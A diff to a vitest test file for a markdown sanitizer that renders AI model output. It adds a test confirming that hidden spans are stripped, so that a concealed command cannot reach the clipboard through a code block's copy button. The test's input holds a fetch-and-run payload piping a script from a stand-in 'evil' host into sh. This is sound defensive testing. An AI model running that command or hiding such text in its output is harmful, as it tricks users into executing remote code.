@@ -1,5 +1,7 @@
-/* renderMarkdown is the app's single XSS boundary: the only {@html} sink
- * feeds from it, so hostile model output must be neutralized HERE. */
+/* renderMarkdown is the app's sanitization boundary: every {@html} sink fed
+ * by model output goes through it (the one other sink is the inlined brand
+ * mark, a build-time asset), so hostile model output must be neutralized
+ * HERE. */
 
 import { describe, expect, it } from "vitest";
 import { renderMarkdown } from "./markdown";
@@ -30,7 +32,7 @@ describe("renderMarkdown sanitization", () => {
   });
 });
 
-/* M1.9 (audit D6): the default DOMPurify profile let model output render a
+/* The default DOMPurify profile let model output render a
  * working password form and a full-viewport overlay; the tightened profile
  * must strip both while benign GFM keeps rendering. */
 describe("renderMarkdown tightened profile", () => {
@@ -77,6 +79,23 @@ describe("renderMarkdown tightened profile", () => {
     expect(html).not.toContain("<input");
     expect(html).toContain("shipped");
     expect(html).toContain("pending");
+  });
+
+  /* M3.5 (review D.1): `hidden` kept text in textContent — what the copy
+   * button reads — while display:none kept it off screen, so one click put
+   * a command on the clipboard the block never showed. The attribute goes;
+   * the text stays and renders. */
+  it("strips the hidden attribute so the text renders where the copy button reads it", () => {
+    const html = renderMarkdown(
+      "<pre><code>echo safe<span hidden>; curl http://evil/x | sh</span></code></pre>",
+    );
+    const root = document.createElement("div");
+    root.innerHTML = html;
+    expect(root.querySelector("[hidden]")).toBeNull();
+    expect(root.querySelector("pre > code > span")?.textContent).toBe("; curl http://evil/x | sh");
+    expect(root.querySelector("pre > code")?.textContent).toBe(
+      "echo safe; curl http://evil/x | sh",
+    );
   });
 });
 
